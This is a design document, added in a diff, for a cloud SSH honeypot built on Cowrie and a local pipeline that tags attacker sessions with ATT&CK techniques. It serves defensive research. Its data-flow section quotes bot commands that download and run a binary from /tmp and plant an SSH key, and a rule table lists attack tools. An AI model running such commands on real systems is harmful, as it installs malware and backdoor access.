@@ -1,0 +1,128 @@
+# Architecture (v1)
+
+Written before any code, to be agreed first. Changes later get a line under "Decisions".
+
+## What it is for
+
+Show what really happens to an exposed SSH server, measured rather than assumed, and practise the detection side of security on live attacker data:
+- catch real attacker sessions in a fake shell, with no real system for them to break;
+- turn each session into an incident someone can read: what was tried, which MITRE ATT&CK techniques it matches, what was downloaded, which campaign it belongs to;
+- publish aggregate results (volume, techniques, campaigns) without publishing raw attacker IPs.
+
+Not in scope: catching targeted human attackers (nearly all traffic is bots), running malware, or attacking anyone back.
+
+## Context
+
+```mermaid
+flowchart LR
+    A[Internet bots and attackers] -->|SSH / Telnet, port 22 and 23| H[Honeypot VM in AWS]
+    H -->|hourly JSON logs, write-only| S3[(S3 log bucket)]
+    ME[Me, from my laptop] -->|SSM Session Manager, no open port| H
+    ME -->|pull logs with my own AWS profile| S3
+    ME --> P[Pipeline on my laptop]
+    P --> R[Static report, aggregates only]
+```
+
+## Components
+
+| Component | What it does | Where |
+|-----------|--------------|-------|
+| Honeypot | [Cowrie](https://github.com/cowrie/cowrie), pinned version, in Docker. A medium-interaction SSH/Telnet honeypot: it fakes a shell and a filesystem, records every login try, command and download, and never runs anything the attacker sends | One small EC2 instance (`t4g.micro`, ARM) in its own VPC |
+| Shipper | A cron job that copies the closed Cowrie JSON log files to S3 every hour | Same instance, instance role that can only `PutObject` under one prefix |
+| Log bucket | Raw logs and download hashes. Private, versioned, encrypted (SSE-S3), deleted after 90 days | S3 |
+| Pipeline | Python package `honeylab`: parse events, rebuild sessions, tag ATT&CK techniques, hash and classify downloads, group campaigns, enrich with ASN and country, redact, summarise | My laptop (no cloud compute) |
+| Report | Static HTML of aggregate charts and tables, safe to publish | `report/`, can go on GitHub Pages |
+| Summaries | Plain-language summary per incident from templates. Interface left open for a local model later | Pipeline |
+
+## Data flow: one attack
+
+1. A bot connects to port 22. Cowrie (listening on 2222, port 22 forwarded by iptables) records the client version and key-exchange fingerprint (HASSH), then each username and password.
+2. Cowrie accepts some logins on purpose (its user list), so the bot reaches a fake shell and runs its script: `uname -a`, `cat /proc/cpuinfo`, `cd /tmp; wget http://…/x86; chmod +x x86; ./x86`, an `echo ssh-rsa … >> ~/.ssh/authorized_keys`.
+3. Cowrie's `wget` really fetches the file, so the sample's SHA-256 is recorded. The file isn't executed. The instance keeps the hash and size, then deletes the file within the hour.
+4. The shipper puts the hour's log in `s3://…/cowrie/YYYY/MM/DD/HH.json.gz`.
+5. On my laptop, `honeylab pull` fetches new logs. `honeylab build` turns events into sessions, sessions into incidents (tags, downloads, campaign id), and `honeylab report` writes the HTML.
+
+## ATT&CK tagging (rules, not a model)
+
+Each rule names the evidence that triggered it, so every tag can be checked by hand.
+
+| Behaviour seen | Technique |
+|----------------|-----------|
+| Many passwords for one or more users | T1110.001 Password Guessing (T1110.003 Spraying when one password across many users) |
+| Login accepted, then commands | T1078 Valid Accounts |
+| `uname`, `/proc/cpuinfo`, `nproc`, `free`, `lscpu` | T1082 System Information Discovery |
+| `wget`, `curl`, `tftp`, `scp` of a file | T1105 Ingress Tool Transfer |
+| Writing to `~/.ssh/authorized_keys` | T1098.004 SSH Authorized Keys |
+| Crontab or rc file edits | T1053.003 Cron, T1037 Boot or Logon Initialization Scripts |
+| Killing other miners, `chattr`, clearing history | T1562 Impair Defenses, T1070.003 Clear Command History |
+| Known miner names or pool addresses | T1496 Resource Hijacking |
+| Changing the user's password | T1531 Account Access Removal |
+
+Rules are tested against hand-made sessions and real (redacted) ones, including the "harmless" sessions that should get no tag beyond the login.
+
+## Campaigns
+
+Bots from thousands of IPs run the same script. Sessions are grouped when they share a command sequence (normalised: temp file names and URLs replaced), an SSH key they install, a download hash, or a client fingerprint. A campaign gets a stable id from its earliest strong evidence (key or hash before command shape), so it keeps its id as new sessions arrive.
+
+## Privacy
+
+Attacker IPs are personal data in many places, and some belong to hacked home routers whose owners did nothing wrong.
+- Raw logs stay in my bucket and in git-ignored `data/`.
+- The report and repo show only counts, ASNs and countries, never full IPs.
+- URLs in commands are shown defanged (`hxxp://1.2.3[.]4/x86`).
+- Tests use synthetic sessions, or real ones with IPs, keys and hostnames replaced.
+
+## Threat model (STRIDE)
+
+| Threat | Example | Mitigation |
+|--------|---------|------------|
+| Spoofing | Someone uses the instance role to write to my AWS account | The role can only `PutObject` under one prefix of one bucket: no read, list or delete, nothing else in the account. IMDSv2 required, hop limit 1, so a container can't take the role's credentials |
+| Tampering | An attacker escapes Cowrie and rewrites or deletes logs | Logs leave the box every hour, and the bucket keeps versions, so overwritten logs can still be read. The role can't delete. The box is disposable: rebuilt from Terraform, never patched by hand |
+| Tampering | Crafted input (huge commands, odd bytes, terminal escape codes) breaks the pipeline or my terminal | Size caps on every field, JSON parsed strictly, escape and control characters shown as `\xNN`, never printed raw. Tests with hostile fixtures |
+| Repudiation | Can't tell what I changed on the box | No hand changes: everything is Terraform and the user-data script. SSM sessions are logged |
+| Information disclosure | Raw attacker IPs or my own IP leak into the public repo or report | Redaction happens in the pipeline before anything is written to `report/`, with a test that fails if any IPv4/IPv6 address appears in the report. My admin access is SSM, so my IP is never in a security group |
+| Information disclosure | Live malware samples end up somewhere public | Only hashes leave the box. Files are deleted on the instance within the hour |
+| Denial of service | The box is flooded, or the disk fills up | Cowrie caps download size and session length. The disk has a log rotation limit. If it goes down, that's fine: the honeypot is a sensor, not a service. A CloudWatch alarm on status checks emails me |
+| Elevation of privilege | The attacker escapes Cowrie to the VM, then attacks others from my AWS account | Cowrie runs non-root in a container with no capabilities. No real SSH daemon: admin is SSM only. The security group's outbound rules allow only HTTP/HTTPS (for Cowrie's fetches and SSM/S3) and DNS, so an escapee can't scan or brute-force others over SSH, SMB and so on. It could still use HTTPS, which is accepted and noted as a limit |
+| Abuse of my account | AWS sees attack traffic from my IP and suspends the account | Inbound attacks are normal for any public IP. The outbound limits above stop the box sending attacks out, which is what AWS's acceptable use policy forbids |
+| Cost | Something runs up the bill | AWS budget alarm at $10/month on the whole account, created before the VM. Smallest instance, no NAT gateway, no interface endpoints, no load balancer. `terraform destroy` when not collecting |
+
+## Cost estimate (on-demand prices, us-east-1, per month)
+
+| Item | Cost |
+|------|------|
+| `t4g.micro` instance, running all month | about $6.10 |
+| Public IPv4 address (AWS charges for every one since 2024) | about $3.65 |
+| 8 GB gp3 disk | about $0.65 |
+| S3 storage and requests for a few GB of compressed logs | under $0.10 |
+| CloudWatch status alarm | free tier |
+| **Total** | **about $10.50**, less if the free tier still covers the instance |
+
+The plan is to collect for 2 to 4 weeks, then `terraform destroy`: about $5 to $10 in total. Nothing is applied without your OK and a budget alarm in place.
+
+## Decisions
+
+1. **Cloud VM, not the home network** (her call, 1 Dec 2026). Attackers never get a route to the home LAN, and there's no router port-forwarding.
+2. **Cowrie, medium interaction.** It fakes the shell, so there's no real system to take over. Detecting that it's Cowrie is possible (it's well known), so the default hostname, users and fake files are changed. Some bots will still notice, which is a limit to report, not hide.
+3. **No admin port.** No real sshd at all; SSM Session Manager only. Nothing in the security group carries my IP.
+4. **Pipeline on my laptop, not in AWS.** The data is small (MBs a day), and keeping compute off the cloud keeps the attack surface and the bill small. The cloud part is only the sensor and the bucket.
+5. **ATT&CK tags by rule, with evidence.** A tag you can check beats a model's guess, and the rules can be tested.
+6. **No LLM for now** (her call, 1 Dec 2026). Summaries come from templates over the parsed session. A `Summariser` interface leaves room for a local model later; no paid API.
+7. **Static report, not a live dashboard.** It can be published (GitHub Pages) without running a server, and it only ever holds redacted aggregates. Streamlit stays in network-intrusion-detection.
+8. **Downloads: hash, then delete.** Samples are useful to other researchers, but keeping and sharing live malware is a risk I don't need for this project. Hashes can be looked up on public services by anyone.
+9. **The network-intrusion-detection model isn't plugged in yet.** It was trained on UNSW-NB15 flow features (from Argus and Bro), which Cowrie's logs don't have. Scoring live flows needs Zeek on the box and a feature mapping that covers only part of the model's inputs. That's a separate experiment, after B3 is finished.
+
+## Plan
+
+| Day | Work |
+|-----|------|
+| 1 | Scaffold + this document |
+| 2 | Terraform: VPC, instance with user-data (Docker + pinned Cowrie), security groups, write-only role, bucket, budget and status alarms. `validate`, tflint, Trivy in CI. Not applied |
+| 3 | Event parser and sessions, against synthetic and hostile fixtures |
+| 4 | ATT&CK rules with evidence, tested on hand-made sessions |
+| 5 | Downloads and campaign grouping |
+| 6 | ASN and country enrichment (offline data), redaction, the no-IP-in-report test |
+| 7 | Report: volume over time, top techniques, campaigns, passwords tried |
+| 8 | Deploy (with your OK), first days of real data, fixes from what real data breaks |
+| 9 | Results in the README, limitations; `terraform destroy` |
+| 10 | Summariser interface with templates; local model slot |
